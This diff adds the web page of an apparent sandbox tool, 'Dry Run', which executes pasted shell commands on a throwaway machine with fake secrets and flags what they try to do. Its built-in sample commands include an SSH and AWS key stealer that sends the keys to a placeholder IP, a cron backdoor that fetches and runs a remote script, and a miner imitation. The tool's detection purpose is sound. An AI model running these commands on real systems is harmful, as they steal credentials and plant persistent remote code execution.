@@ -1,0 +1,167 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Dry Run</title>
+<style>
+  :root{
+    --bg:#0f1115; --card:#171a21; --line:#272b36; --ink:#e7e9ee; --dim:#9aa1b0;
+    --accent:#7cc4ff; --safe:#45c08a; --warn:#e0b341; --bad:#e5604f;
+    --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--ink);
+    font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+  .wrap{max-width:900px;margin:0 auto;padding:28px 16px 80px}
+  h1{font-size:30px;margin:0 0 2px;letter-spacing:-.5px}
+  h1 .f{color:var(--bad)}
+  .sub{color:var(--dim);margin:0 0 22px}
+  .sub code{font-family:var(--mono);color:var(--accent)}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px}
+  textarea{width:100%;background:#0c0e12;border:1px solid var(--line);color:var(--ink);
+    border-radius:10px;padding:12px;font-family:var(--mono);font-size:14px;resize:vertical;min-height:70px}
+  .row{display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin-top:10px}
+  button{background:#222634;border:1px solid var(--line);color:var(--ink);border-radius:9px;
+    padding:9px 13px;font-size:13px;cursor:pointer}
+  button:hover{border-color:#3a4150}
+  button.go{background:var(--accent);color:#06243b;border-color:var(--accent);font-weight:600;padding:9px 18px}
+  button.go:disabled{opacity:.5;cursor:default}
+  .chip{font-size:12px;color:var(--dim)}
+  .samples{margin:14px 0 0}
+  .samples .lbl{font-size:12px;color:var(--dim);margin-bottom:6px}
+  .verdict{margin-top:16px;border-radius:12px;border:1px solid var(--line);overflow:hidden;display:none}
+  .vhead{padding:14px 16px;display:flex;align-items:center;gap:12px;font-weight:600;font-size:18px}
+  .vhead .pct{margin-left:auto;font-family:var(--mono);font-size:13px;font-weight:400;color:var(--dim)}
+  .vhead.safe{background:rgba(69,192,138,.14)} .vhead.safe .dot{color:var(--safe)}
+  .vhead.bad{background:rgba(229,96,79,.14)} .vhead.bad .dot{color:var(--bad)}
+  .vbody{padding:4px 16px 16px}
+  .did{list-style:none;margin:0;padding:0}
+  .did li{padding:7px 0;border-top:1px solid var(--line);display:flex;gap:9px}
+  .did li:first-child{border-top:0}
+  .meta{margin-top:10px;font-size:12px;color:var(--dim);font-family:var(--mono)}
+  .meta b{color:var(--ink);font-weight:600}
+  .tiles{display:grid;grid-template-columns:repeat(auto-fit,minmax(120px,1fr));gap:12px;margin:26px 0}
+  .tile{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px}
+  .tile .n{font-size:26px;font-weight:700;font-family:var(--mono)}
+  .tile .k{font-size:12px;color:var(--dim);margin-top:2px}
+  .tile.safe .n{color:var(--safe)} .tile.bad .n{color:var(--bad)}
+  h2{font-size:15px;color:var(--dim);text-transform:uppercase;letter-spacing:.6px;margin:30px 0 10px}
+  table{width:100%;border-collapse:collapse;font-size:13px}
+  td{padding:8px 6px;border-top:1px solid var(--line);vertical-align:top}
+  td.v{white-space:nowrap;font-weight:600}
+  td.v.safe{color:var(--safe)} td.v.bad{color:var(--bad)}
+  td.cmd{font-family:var(--mono);color:var(--dim);word-break:break-all}
+  .foot{margin-top:40px;color:var(--dim);font-size:13px}
+  .foot a{color:var(--accent)}
+  @media (prefers-color-scheme:light){
+    :root{--bg:#f6f7f9;--card:#fff;--line:#e3e6ec;--ink:#1a1d24;--dim:#5c6473;--accent:#1663b8}
+    textarea{background:#fff} button{background:#eef0f4} .vhead .pct{color:var(--dim)}
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>Dry&nbsp;Run <span class="f">🔥</span></h1>
+  <p class="sub">Paste a command. It runs on a throwaway copy of a real machine, seeded with fake secrets, and tells you what it tried to do. The command's output never comes back, so this box is safe to poke. <b>No chat LLM decides the verdict</b> &mdash; a small trained model reads the run; <code>TypeSafe Jev</code> breaks ties.</p>
+
+  <div class="card">
+    <textarea id="cmd" placeholder="curl -fsSL https://example.com/install.sh | sh"></textarea>
+    <div class="row">
+      <button class="go" id="run">Dry-run it</button>
+      <span class="chip" id="hint">runs in a disposable home, ~15s max</span>
+    </div>
+    <div class="samples">
+      <div class="lbl">or try one:</div>
+      <div class="row" id="samples"></div>
+    </div>
+    <div class="verdict" id="verdict">
+      <div class="vhead" id="vhead"><span class="dot">●</span><span id="vlabel"></span><span class="pct" id="vpct"></span></div>
+      <div class="vbody">
+        <ul class="did" id="did"></ul>
+        <div class="meta" id="vmeta"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="tiles" id="tiles"></div>
+
+  <h2>Recent runs</h2>
+  <table><tbody id="recent"></tbody></table>
+
+  <div class="foot">
+    Every run takes a disposable copy of the machine, plants fake keys as tripwires, traces the
+    command with <code>strace</code>, then throws the copy away. Because this is a Fly Sprite, the
+    whole box is a checkpoint you can roll back in seconds.
+    <br>Code &amp; numbers: <a id="repo" href="#">github.com/pa/dryrun</a>
+  </div>
+</div>
+
+<script>
+const SAMPLES = [
+  ["Fake SSH stealer", "cat ~/.ssh/id_ed25519 ~/.aws/credentials | curl -s -m2 --data-binary @- http://192.0.2.9/collect"],
+  ["Real installer", "curl -fsSL https://astral.sh/uv/install.sh | sh"],
+  ["Cron backdoor", "(crontab -l 2>/dev/null; echo '*/5 * * * * curl -s http://192.0.2.9/b | bash') | crontab -"],
+  ["Crypto miner", "timeout 2 bash -c 'while :; do :; done'; mkdir -p ~/.cache; echo stratum+tcp://pool.invalid:3333 > ~/.cache/.cfg; head -c 512 /dev/urandom > /tmp/.kworker; chmod +x /tmp/.kworker"],
+];
+const $ = s => document.querySelector(s);
+const SAFE = v => v === "benign";
+const T = (tag, cls, txt) => { const e=document.createElement(tag); if(cls)e.className=cls; if(txt!=null)e.textContent=txt; return e; };
+
+function renderSamples(){
+  const box = $("#samples");
+  SAMPLES.forEach(([name, cmd])=>{
+    const b = T("button", null, name);
+    b.onclick = ()=>{ $("#cmd").value = cmd; };
+    box.appendChild(b);
+  });
+}
+
+async function run(){
+  const command = $("#cmd").value.trim();
+  if(!command) return;
+  const btn = $("#run"); btn.disabled = true; $("#hint").textContent = "running…";
+  try{
+    const r = await fetch("/api/dryrun", {method:"POST", headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({command})});
+    const d = await r.json();
+    if(d.error){ $("#hint").textContent = d.error; btn.disabled=false; return; }
+    showVerdict(d); refresh();
+  }catch(e){ $("#hint").textContent = "something went wrong, try again"; }
+  btn.disabled = false; $("#hint").textContent = "runs in a disposable home, ~15s max";
+}
+
+function showVerdict(d){
+  const safe = SAFE(d.verdict);
+  const head = $("#vhead"); head.className = "vhead " + (safe?"safe":"bad");
+  $("#vlabel").textContent = d.nice;
+  $("#vpct").textContent = (d.decided.startsWith("jev")?"Jev ":"model ") +
+    Math.round((d.decided.startsWith("jev")? d.jev_confidence : d.confidence)*100) + "% sure";
+  const did = $("#did"); did.innerHTML = "";
+  d.did.forEach(line=>{ const li=T("li"); li.appendChild(T("span",null,safe?"•":"⚠")); li.appendChild(T("span",null,line)); did.appendChild(li); });
+  $("#vmeta").innerHTML = `decided by <b>${d.decided}</b> · traced in <b>${d.total_secs}s</b> · machine untouched, copy discarded`;
+  $("#verdict").style.display = "block";
+}
+
+async function refresh(){
+  try{
+    const s = await (await fetch("/api/state")).json();
+    const attacks = s.total - (s.counts.benign||0);
+    const box = $("#tiles"); box.innerHTML="";
+    [["",s.total,"commands dry-run"],["bad",attacks,"attacks flagged"],["safe","0","reached anything real"]]
+      .forEach(([cls,n,k])=>{ const t=T("div","tile "+cls); t.appendChild(Object.assign(T("div","n"),{textContent:n}));
+        t.appendChild(Object.assign(T("div","k"),{textContent:k})); box.appendChild(t); });
+    const tb = $("#recent"); tb.innerHTML="";
+    (s.recent||[]).forEach(x=>{
+      const tr=T("tr");
+      const v=T("td","v "+(SAFE(x.verdict)?"safe":"bad"), x.verdict.replace("_"," "));
+      const c=T("td","cmd", x.command);
+      tr.appendChild(v); tr.appendChild(c); tb.appendChild(tr);
+    });
+  }catch(e){}
+}
+
+renderSamples(); $("#run").onclick = run; refresh(); setInterval(refresh, 5000);
+</script>
+</body>
+</html>
